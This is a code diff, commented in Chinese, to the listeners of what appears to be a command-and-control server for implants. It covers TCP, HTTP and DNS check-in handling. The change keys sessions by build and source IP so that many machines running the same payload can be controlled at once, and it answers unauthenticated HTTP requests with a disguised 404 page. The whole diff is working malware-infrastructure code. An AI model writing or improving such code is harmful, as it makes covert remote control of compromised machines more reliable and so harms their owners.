@@ -139,8 +139,20 @@ class TcpListener:
             # 拿到 build_id 的人反复重连就能把在线会话的通道顶掉，真载荷
             # 下一帧解密失败被丢弃，表现为「在线但命令全超时」的 DoS。
             # 真正的通道升级在主循环里：用 pending 成功解开一帧才认。
-            existing = self.server.registry.by_build(build_hex)
-            if existing is not None and existing.transport == "tcp":
+            existing = self.server.registry.by_build(build_hex, ip)
+            reuse = existing is not None and existing.transport == "tcp"
+            if reuse and existing.alive and existing.conn is not None \
+                    and existing.ip and existing.ip != ip:
+                # 同一个 build 的第二台机器上线。
+                #
+                # 会话键只有 build_id，两台跑同一份 payload 的机器算出来的
+                # 键完全一样。复用会把前一台的正式通道换成这台的，前一台
+                # 此后每一帧都解不开被静默丢弃（会话看着还是绿的在线的），
+                # 等它自己超时重连又把通道抢回去——两台来回抢，控制台里
+                # 永远只剩一台，另一边所有命令超时。
+                # 连接还在、IP 又不是同一个，说明这是另一台机器，另开一条。
+                reuse = False
+            if reuse:
                 sess = existing
                 sess.ip = ip
                 sess.pending_channel = ch
@@ -380,30 +392,45 @@ class HttpListener:
                 ack, ch, build_hex = srv.accept_hello(body, ip, "http")
             except ProtocolError:
                 return 403, b""
-            sess = srv.registry.by_build(build_hex)
+            sid = session_id_for(bytes.fromhex(build_hex))
+            # 找会话的键必须是「植入体自报的名字 + 来源 IP」。
+            #
+            # 植入体的名字只由 build_id 算出，两台跑同一份 payload 的机器
+            # 名字完全一样。只 get(sid) 的话第二台会拿到第一台的会话对象，
+            # 把它的 pending 通道和 ip 覆盖掉，第一台此后每次轮询都解密
+            # 失败、被静默丢弃——控制台里只剩最后上线的那一台。
+            sess = srv.registry.by_alias(sid, ip)
             if sess is not None and sess.transport not in ("http", "https"):
-                # 同一 build_id 却以别的传输在跑（例如先投了 TCP 样本、
-                # 又投了 HTTP 样本）。不能复用：把它的 channel 换成 HTTP 的
-                # 会让 TCP 那条长连接的下一帧解密失败，表现为「会话还在但
-                # 所有命令都超时」。这里按确定性 ID 另开一个 HTTP 会话。
+                # 同一 build 却在别的传输上跑（先投了 TCP 样本又投 HTTP
+                # 样本）。不能复用：换掉 channel 会让 TCP 那条长连接的
+                # 下一帧解密失败，表现为「会话还在但命令全超时」。
                 sess = None
-            if not sess:
-                # 用确定性派生的 ID，保证与植入体请求头里的 X-Yj-Session 一致
-                sid = session_id_for(bytes.fromhex(build_hex))
-                sess = srv.registry.get(sid)
-                if sess is None:
-                    sess = Session(sid)
-                    sess.build_id = build_hex
-                    sess.transport = "http"
-                    sess.ip = ip
-                    # 注册失败（容量满）必须显式回绝。
-                    #
-                    # 不能忽略返回值：会话没进注册表却照样返回 200 + ack，
-                    # 植入体认为握手成功，随后每次轮询带 X-Yj-Session 来找，
-                    # registry.get 永远 None，一路 404。
-                    # 回 503 让它走重连退避。
-                    if not srv.registry.add(sess):
-                        return 503, b"<html><body>Service Unavailable</body></html>"
+            if sess is None:
+                cand = srv.registry.get(sid)
+                if cand is not None and cand.transport in ("http", "https") \
+                        and cand.ip == ip:
+                    sess = cand
+            if sess is None:
+                # 名字被另一台占着（同 build 不同 IP）就派生第二个名字。
+                # 不能用同一个 sid 建新会话：registry.add 是往 dict 里塞，
+                # 同键会把那台真在跑的会话整个顶掉。
+                new_sid = sid
+                if srv.registry.get(new_sid) is not None:
+                    from ..common.protocol import session_id_for_ip
+                    new_sid = session_id_for_ip(bytes.fromhex(build_hex), ip)
+                sess = Session(new_sid)
+                sess.build_id = build_hex
+                sess.transport = "http"
+                sess.ip = ip
+                sess.alias = sid
+                # 注册失败（容量满）必须显式回绝。
+                #
+                # 不能忽略返回值：会话没进注册表却照样返回 200 + ack，
+                # 植入体认为握手成功，随后每次轮询带 X-Yj-Session 来找，
+                # registry.get 永远 None，一路 404。
+                # 回 503 让它走重连退避。
+                if not srv.registry.add(sess):
+                    return 503, b"<html><body>Service Unavailable</body></html>"
             # 不直接覆盖 sess.channel：同 TCP，握手只证明服务端持有 psk。
             # HTTP 是轮询式，没有长连接可挂，pending 的验证发生在下一帧
             # 解封时（见下面的数据帧分支）——那一帧若能用新 ch 解开，
@@ -419,6 +446,14 @@ class HttpListener:
         # 2) 数据帧
         sess_id = headers.get("X-Yj-Session") or headers.get("x-yj-session")
         sess = srv.registry.get(sess_id) if sess_id else None
+        if sess is not None and sess.ip and sess.ip != ip:
+            # 同名会话属于另一台机器（同一份 payload 的确定性 sid 相同），
+            # 不能拿它的通道解这一帧——序号会对不上，两台的轮询互相踩。
+            sess = None
+        if sess is None and sess_id:
+            # 会话被 rekey 过（同一 build 的另一台机器上线时换过 id），
+            # 植入体手里还是老名字。按「老名字 + 同 IP」认回来。
+            sess = srv.registry.by_alias(sess_id, ip)
         if not sess or (not sess.channel and not sess.pending_channel):
             # 未握手：返回伪装内容
             return 404, b"<html><body>404 Not Found</body></html>"
@@ -597,6 +632,13 @@ class DnsListener:
                 blob = b""
 
         sess = self.server.registry.get(sid)
+        if sess is not None and sess.ip and sess.ip != addr[0]:
+            # 名字撞上但来源不同：另一台同 build 的机器，别碰它的通道。
+            sess = None
+        if sess is None:
+            # 会话被 rekey 过（另一台同 build 的机器上线时换过 id），
+            # 植入体手里还是编译期算出的老 sid。
+            sess = self.server.registry.by_alias(sid, addr[0])
         # 键必须带来源 IP：DNS 走 UDP，源地址可伪造，只用 sid 做键会让
         # 不同来源的包被拼进同一个缓冲区，也能被用来跨源覆盖分页。
         key = (sid, addr[0])
@@ -640,11 +682,24 @@ class DnsListener:
             except ProtocolError:
                 return self._nxdomain(tid, data)
             sess = self.server.registry.get(sid)
+            if sess is not None and sess.ip and sess.ip != addr[0]:
+                # 同 HTTP：sid 由 build_id 派生，两台同 build 的机器名字相同。
+                # 名字撞上但来源不同，说明是另一台，别顶掉它的通道。
+                sess = None
             if sess is None:
-                sess = Session(sid)
+                sess = self.server.registry.by_alias(sid, addr[0])
+            if sess is None:
+                # 名字已被另一台占着就派生第二个名字，同键 add 会把那台
+                # 真在跑的会话整个顶掉（dict 同键覆盖）。
+                new_sid = sid
+                if self.server.registry.get(new_sid) is not None:
+                    from ..common.protocol import session_id_for_ip
+                    new_sid = session_id_for_ip(bytes.fromhex(build_hex), addr[0])
+                sess = Session(new_sid)
                 sess.build_id = build_hex
                 sess.transport = "dns"
                 sess.ip = addr[0]
+                sess.alias = sid
                 # 同 HTTP：注册失败要回 NXDOMAIN 而不是假装握手成功。
                 # DNS 没有状态码可用，NXDOMAIN 会让植入体按「解析失败」
                 # 走重试路径，比给它一个 ack 然后永远拿不到响应好。
@@ -668,7 +723,9 @@ class DnsListener:
         if not frames:
             return self._empty_reply(tid, question)
         sess.last_seen = time.time() * 1000
-        self.server.registry.touch(sid)
+        # 用 sess.id 而不是查询名里的 sid：会话可能已被 rekey，
+        # touch(sid) 会去摸一个不存在的旧 id，判活就白做了。
+        self.server.registry.touch(sess.id)
         out = []
         for sealed in frames:
             # 先 pending 后正式通道，能解开 pending 就说明对端持有 psk，升级。
